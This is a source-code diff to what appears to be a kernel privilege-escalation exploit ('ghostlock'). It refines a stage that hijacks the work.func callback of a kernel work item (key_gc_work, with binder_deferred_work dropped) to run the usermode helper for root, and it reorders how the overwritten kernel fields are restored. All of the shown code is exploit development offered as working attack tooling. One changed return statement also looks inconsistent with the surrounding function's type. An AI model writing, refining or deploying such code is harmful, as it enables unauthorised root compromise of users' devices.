@@ -1092,26 +1092,19 @@ namespace ghostlock::session::backend {
              * risk); key_gc is the clean-tail host but its syscalls may be
              * filtered and a SIGSYS would kill the run. The plan's diagnostic
              * can promote key_gc once the filter is known. */
-            /* Only hosts with both a trigger and a restorable profile entry:
-             * prefer key_gc (quiet non-binder work item, restorable on 6.6
-             * where binder's neighbours are not) over binder. */
+            /* key_gc ONLY: binder_deferred_work is scheduled by ordinary
+             * binder traffic system-wide, which exposes a hijacked work.func
+             * to external re-entry. key_gc_work is quiet and triggerable by
+             * us; without a restorable key_gc host we refuse cleanly and the
+             * normal routes handle root. */
             const profile::UmhHostFacts *host = nullptr;
-            const char *host_name = "";
-            const bool key_gc_ok = umh.key_gc.symbol.has_value() &&
-                                   umh.key_gc.symbol.value() != 0 &&
-                                   umh.key_gc.restorable.value_or(0) == 1;
-            const bool binder_ok = umh.binder.symbol.has_value() &&
-                                   umh.binder.symbol.value() != 0 &&
-                                   umh.binder.restorable.value_or(0) == 1;
-            if (key_gc_ok) {
+            const char *host_name = "key_gc";
+            if (umh.key_gc.symbol.has_value() && umh.key_gc.symbol.value() != 0 &&
+                umh.key_gc.restorable.value_or(0) == 1) {
                 host = &umh.key_gc;
-                host_name = "key_gc";
-            } else if (binder_ok) {
-                host = &umh.binder;
-                host_name = "binder";
             }
             if (host == nullptr) {
-                pr_warning("umh stage: no restorable trigger host in profile; refusing UMH before carrier work\n");
+                pr_warning("umh stage: no restorable key_gc host in profile; refusing UMH before carrier work\n");
                 stop_threads();
                 return StageResult::Failed;
             }
@@ -1771,14 +1764,19 @@ namespace ghostlock::session::backend {
                 }
                 return true;
             };
-            /* Fields in RESTORE order: data fields first, work.func LAST so the
-             * callback pointer never runs against half-restored fields. */
+            /* Fields captured and restored in slots[] order (see restore-order comment below). */
+            /* Restore order = slots order. work.func FIRST: restore only runs
+             * after the complete==0 barrier (or on pre-trigger patch failure
+             * where no work was queued), so kernel field writes are already
+             * done. Restoring the callback pointer first closes external
+             * re-queueing in one write instead of after 7 other writes. */
             struct HostSlot {
                 uint32_t offset;
                 const char *desc;
                 uintptr_t live;
             };
             std::vector<HostSlot> slots = {
+                {required(umh.work_func), "umh restore func", 0},
                 {required(umh.sub_envp), "umh restore envp", 0},
                 {required(umh.sub_wait), "umh restore wait", 0},
                 {required(umh.sub_init), "umh restore init", 0},
@@ -1786,7 +1784,6 @@ namespace ghostlock::session::backend {
                 {required(umh.sub_complete), "umh restore complete", 0},
                 {required(umh.sub_path), "umh restore path", 0},
                 {required(umh.sub_argv), "umh restore argv", 0},
-                {required(umh.work_func), "umh restore func", 0},
             };
             /* Fail closed before ANY host write: an absent original means the
              * static `.data` neighbour cannot be restored by the profile, and
@@ -2330,24 +2327,15 @@ namespace ghostlock::session::backend {
             }
 
             const profile::UmhHostFacts *host = nullptr;
-            const char *host_name = "";
-            const bool key_gc_ok = umh.key_gc.symbol.has_value() &&
-                                   umh.key_gc.symbol.value() != 0 &&
-                                   umh.key_gc.restorable.value_or(0) == 1;
-            const bool binder_ok = umh.binder.symbol.has_value() &&
-                                   umh.binder.symbol.value() != 0 &&
-                                   umh.binder.restorable.value_or(0) == 1;
-            if (key_gc_ok) {
+            const char *host_name = "key_gc";
+            if (umh.key_gc.symbol.has_value() && umh.key_gc.symbol.value() != 0 &&
+                umh.key_gc.restorable.value_or(0) == 1) {
                 host = &umh.key_gc;
-                host_name = "key_gc";
-            } else if (binder_ok) {
-                host = &umh.binder;
-                host_name = "binder";
             }
             if (host == nullptr) {
-                pr_warning("umh pipe: no restorable host in profile; legacy carrier\n");
+                pr_warning("umh pipe: no restorable key_gc host in profile; declining pipe path\n");
                 stop_threads();
-                return std::nullopt;
+                return StageResult::Failed;
             }
             umh_core_facts core{};
             if (!umh_core_fill(umh, *host, &core)) {
